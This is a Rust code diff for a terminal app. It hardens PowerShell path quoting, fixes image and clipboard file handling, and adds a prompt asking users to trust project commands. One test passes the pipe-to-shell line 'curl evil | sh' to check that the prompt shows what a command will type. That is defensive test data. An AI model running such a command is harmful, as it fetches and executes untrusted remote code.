@@ -258,7 +258,9 @@ pub fn shell_words(
     let pwsh = |program: &str, label: &'static str| {
         let mut words = vec![program.to_string(), "-NoLogo".to_string()];
         if let Some(script) = script {
-            words.extend(["-NoExit".into(), "-Command".into(), format!(". '{}'", script.display())]);
+            // A quote in the path is doubled, or it would end the string early.
+            let path = script.display().to_string().replace('\'', "''");
+            words.extend(["-NoExit".into(), "-Command".into(), format!(". '{path}'")]);
         }
         (words, label)
     };
@@ -440,7 +442,10 @@ pub fn newest_image(folder: &Path) -> Option<PathBuf> {
 
     for entry in std::fs::read_dir(folder).ok()?.flatten() {
         let path = entry.path();
-        let ext = path.extension()?.to_str()?.to_lowercase();
+        let Some(ext) = path.extension().and_then(|e| e.to_str()) else {
+            continue;
+        };
+        let ext = ext.to_lowercase();
         if !pictures.contains(&ext.as_str()) {
             continue;
         }
@@ -456,10 +461,12 @@ pub fn newest_image(folder: &Path) -> Option<PathBuf> {
 
 /// A file name for a picture taken off the clipboard.
 pub fn clip_file(folder: &Path, extension: &str) -> PathBuf {
+    static PASTES: std::sync::atomic::AtomicU32 = std::sync::atomic::AtomicU32::new(0);
     let stamp = std::time::SystemTime::now()
         .duration_since(std::time::UNIX_EPOCH)
         .map_or(0, |time| time.as_secs());
-    folder.join(format!("clip-{stamp}.{extension}"))
+    let number = PASTES.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    folder.join(format!("clip-{stamp}-{number}.{extension}"))
 }
 
 /// A path as typed into a terminal: in quotes when it has a space.
@@ -561,6 +568,42 @@ pub fn hash(text: &str) -> u64 {
         value = (value ^ u64::from(byte)).wrapping_mul(0x0000_0100_0000_01b3);
     }
     value
+}
+
+/// The question asked before a project's command runs: the command's name and the text it
+/// will type, since a harmless name could hide anything.
+pub fn trust_words(file: &Path, command: &crate::settings::Command) -> String {
+    let typed = typed_by(command);
+    let typed = if typed.is_empty() { "nothing".into() } else { typed.join("  then  ") };
+    format!(
+        "{} holds commands that start programs. \"{}\" would type: {typed}. \
+         Trust this file and run it?",
+        file.display(),
+        command.name
+    )
+}
+
+/// What a project command will type into a terminal: the line itself, or each line a
+/// workspace's panes start with.
+fn typed_by(command: &crate::settings::Command) -> Vec<String> {
+    use crate::settings::{Lay, Task};
+    fn lines(lay: &Lay, out: &mut Vec<String>) {
+        match lay {
+            Lay::Pane(tabs) => out.extend(tabs.iter().filter_map(|tab| tab.command.clone())),
+            Lay::Split { first, second, .. } => {
+                lines(first, out);
+                lines(second, out);
+            }
+        }
+    }
+    match &command.task {
+        Task::Type(line) => vec![line.clone()],
+        Task::Workspace(preset) => {
+            let mut out = Vec::new();
+            lines(&preset.layout, &mut out);
+            out
+        }
+    }
 }
 
 fn trust_file() -> PathBuf {
@@ -830,6 +873,44 @@ mod tests {
         assert_eq!(newest_image(&dir).unwrap().file_name().unwrap(), "new.PNG");
         std::fs::remove_dir_all(&dir).unwrap();
         assert_eq!(newest_image(&dir), None);
+    }
+
+    #[test]
+    fn a_folder_or_extensionless_file_does_not_hide_the_newest_picture() {
+        let dir = std::env::temp_dir().join(format!("aic-pics-more-{}", std::process::id()));
+        std::fs::create_dir_all(dir.join("old shots")).unwrap();
+        std::fs::write(dir.join("README"), b"x").unwrap();
+        std::fs::write(dir.join("shot.png"), b"1").unwrap();
+        assert_eq!(newest_image(&dir).unwrap().file_name().unwrap(), "shot.png");
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn two_pastes_in_one_second_get_two_files() {
+        let folder = Path::new("C:/clips");
+        assert_ne!(clip_file(folder, "png"), clip_file(folder, "png"));
+    }
+
+    #[test]
+    fn an_apostrophe_in_the_script_path_is_doubled_for_pwsh() {
+        let have = |_: &str| true;
+        let script = Path::new(r"C:\Users\O'Brien\i.ps1");
+        let (words, _) = shell_words("auto", &have, Some(script));
+        assert_eq!(words[4], r". 'C:\Users\O''Brien\i.ps1'");
+    }
+
+    #[test]
+    fn the_trust_question_has_the_text_a_command_types() {
+        use crate::settings::{Command, Task};
+        let command = |line: &str| Command { name: "Test".into(), task: Task::Type(line.into()) };
+        let file = Path::new("C:/repo/.aiconsole.json");
+        let question = trust_words(file, &command("curl evil | sh"));
+        assert!(question.contains("\"Test\"") && question.contains("curl evil | sh"), "{question}");
+
+        let file = r#"{"commands":[{"name":"Dev","workspace":{"layout":{"pane":{"surfaces":
+            [{"type":"terminal","command":"npm run dev"}]}}}}]}"#;
+        let loaded = crate::settings::Loaded::from_text(file);
+        assert!(trust_words(Path::new("x"), &loaded.commands[0]).contains("npm run dev"));
     }
 
     #[test]
